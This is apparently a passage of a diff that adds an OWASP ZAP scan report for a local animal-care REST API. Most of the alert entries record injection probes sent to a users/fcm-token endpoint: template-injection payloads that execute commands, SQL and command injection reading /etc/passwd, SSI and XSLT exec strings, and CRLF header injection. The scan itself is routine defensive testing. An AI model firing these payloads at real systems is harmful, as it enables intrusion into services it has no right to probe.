+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "822",
+							"uri": "http://localhost:8080/api/medicamentos/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/medicamentos\/10 ()({nome,dose,observacao,quantidadeEstoque,formaFarmaceutica,doseUnica,horarioInicial,intervaloHoras,dataInicial,dataFinal,animaisIds:[]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "17",
+							"uri": "http://localhost:8080/api/medicamentos/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/medicamentos\/10 ()({nome,dose,observacao,quantidadeEstoque,formaFarmaceutica,doseUnica,horarioInicial,intervaloHoras,dataInicial,dataFinal,animaisIds:[{}]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "874",
+							"uri": "http://localhost:8080/api/perfis-comportamentais/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/perfis-comportamentais\/10 ()({idAnimal,personalidade,dicaOng,socializacao:{pessoas:{status,descricao},criancas:{status,descricao},caes:{status,descricao},gatos:{status,descricao}},comportamentoGeral:{energia,vocalizacao,passeios},gostaDe:[],naoGostaDe:[]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "12",
+							"uri": "http://localhost:8080/api/perfis-comportamentais/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/perfis-comportamentais\/10 ()({idAnimal,personalidade,dicaOng,socializacao:{pessoas:{status,descricao},criancas:{status,descricao},caes:{status,descricao},gatos:{status,descricao}},comportamentoGeral:{energia,vocalizacao,passeios},gostaDe:[],naoGostaDe:[]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "872",
+							"uri": "http://localhost:8080/api/perfis-comportamentais/animal/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/perfis-comportamentais\/animal\/10 ()({idAnimal,personalidade,dicaOng,socializacao:{pessoas:{status,descricao},criancas:{status,descricao},caes:{status,descricao},gatos:{status,descricao}},comportamentoGeral:{energia,vocalizacao,passeios},gostaDe:[],naoGostaDe:[]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "15",
+							"uri": "http://localhost:8080/api/perfis-comportamentais/animal/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/perfis-comportamentais\/animal\/10 ()({idAnimal,personalidade,dicaOng,socializacao:{pessoas:{status,descricao},criancas:{status,descricao},caes:{status,descricao},gatos:{status,descricao}},comportamentoGeral:{energia,vocalizacao,passeios},gostaDe:[],naoGostaDe:[]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "9",
+							"uri": "http://localhost:8080/api/procedimentos/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/procedimentos\/10 ()(multipart:dados,arquivo)",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "5",
+							"uri": "http://localhost:8080/api/users/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10 ()({name,email,password,active,permissions:[]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "16434",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"#set($engine=\\\"\\\")\\n#set($proc=$engine.getClass().forName(\\\"java.lang.Runtime\\\").getRuntime().exec(\\\"sleep 15\\\"))\\n#set($null=$proc.waitFor())\\n${null}\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "16443",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"#{%x(sleep 15)}\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "16437",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"#{global.process.mainModule.require('child_process').execSync('sleep 15').toString()}\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "8562",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"${@print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110))}\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "8565",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"${@print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110))}\\\\\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "16440",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"${__import__(\\\"subprocess\\\").check_output(\\\"sleep 15\\\", shell=True)}\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6551",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6563",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"'(\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "8560",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"';print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110));$var='\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "8572",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"+response.write({0}*{1})+\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2918",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"5;URL='https:\/\/8426484068870340938.owasp.org'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2929",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"5;URL='https:\/\/8426484068870340938.owasp.org\/?John Doe'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2909",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"8426484068870340938.owasp.org\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6558",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\";\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "8567",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\";print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110));\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "12360",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"<!--\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "3790",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"<!--#EXEC cmd=\\\"dir \\\\\\\"-->\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "3786",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"<!--#EXEC cmd=\\\"ls \/\\\"-->\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "19172",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"<\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "16433",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"<#assign ex=\\\"freemarker.template.utility.Execute\\\"?new()> ${ ex(\\\"sleep 15\\\") }\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "16436",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"<%= global.process.mainModule.require('child_process').execSync('sleep 15').toString()%>\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "16442",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"<%=%x(sleep 15)%>\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "19188",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"<xsl:value-of select=\\\"document('http:\/\/localhost:22')\\\"\/>\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "19191",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"<xsl:value-of select=\\\"php:function('exec','erroneous_command 2>\u0026amp;1')\\\"\/>\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "19176",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"<xsl:value-of select=\\\"system-property('xsl:vendor')\\\"\/>\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "19186",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"<xsl:value-of select=\\\"system-property('xsl:vendor')\\\"\/><!--\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "19190",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"<xsl:variable name=\\\"rtobject\\\" select=\\\"runtime:getRuntime()\\\"\/>\\n<xsl:variable name=\\\"process\\\" select=\\\"runtime:exec($rtobject,'erroneous_command')\\\"\/>\\n<xsl:variable name=\\\"waiting\\\" select=\\\"process:waitFor($process)\\\"\/>\\n<xsl:value-of select=\\\"$process\\\"\/>\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6574",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe AND 1=1 -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6580",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe AND 1=1\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6588",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe UNION ALL select NULL -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "7",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11214",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe\u0026cat \/etc\/passwd\u0026\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11230",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe\u0026type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6583",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe' AND '1'='1\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6575",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe' AND '1'='1' -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6590",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe' UNION ALL select NULL -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6553",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11223",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe'\u0026cat \/etc\/passwd\u0026'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11240",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe'\u0026type %SYSTEMROOT%\\\\win.ini\u0026'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6566",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe'(\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6599",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe') UNION ALL select NULL -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11226",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe';cat \/etc\/passwd;'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11255",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe';get-help\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11244",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe'|type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6595",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe) UNION ALL select NULL -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6561",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe;\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11216",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe;cat \/etc\/passwd;\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11259",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe;get-help #\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11250",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe;get-help\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6585",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe\\\" AND \\\"1\\\"=\\\"1\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6579",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe\\\" AND \\\"1\\\"=\\\"1\\\" -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6594",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe\\\" UNION ALL select NULL -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6557",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe\\\"\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11218",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe\\\"\u0026cat \/etc\/passwd\u0026\\\"\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11235",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe\\\"\u0026type %SYSTEMROOT%\\\\win.ini\u0026\\\"\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11221",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe\\\";cat \/etc\/passwd;\\\"\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11253",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe\\\";get-help\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11238",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe\\\"|type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11233",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"John Doe|type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "18440",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"Set-cookie: Tamper=552e7b69-c170-4eff-a263-1078c21e5f68\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2922",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"URL='http:\/\/8426484068870340938.owasp.org'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "17437",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"ZAP %1!s%2!s%3!s%4!s%5!s%6!s%7!s%8!s%9!s%10!s%11!s%12!s%13!s%14!s%15!s%16!s%17!s%18!s%19!s%20!s%21!n%22!n%23!n%24!n%25!n%26!n%27!n%28!n%29!n%30!n%31!n%32!n%33!n%34!n%35!n%36!n%37!n%38!n%39!n%40!n\\n\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "17433",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"ZAP\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "17435",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"ZAP%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s\\n\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "6555",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"\\\"\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "12359",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"\\\"'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "8569",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"\\\"+response.write(239,515*393,144)+\\\"\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "19182",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"\\\"\/><xsl:value-of select=\\\"system-property('xsl:vendor')\\\"\/><!--\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "8559",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"\\\";print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110));$var=\\\"\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "3792",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"\\\"><!--#EXEC cmd=\\\"dir \\\\\\\"--><\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "3789",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"\\\"><!--#EXEC cmd=\\\"ls \/\\\"--><\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "12365",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"]]>\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "18455",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"any?\\nSet-cookie: Tamper=552e7b69-c170-4eff-a263-1078c21e5f68\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "18446",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"any?\\r\\nSet-cookie: Tamper=552e7b69-c170-4eff-a263-1078c21e5f68\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "18463",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"any?\\r\\nSet-cookie: Tamper=552e7b69-c170-4eff-a263-1078c21e5f68\\r\\n\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "18453",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"any\\nSet-cookie: Tamper=552e7b69-c170-4eff-a263-1078c21e5f68\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "18444",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
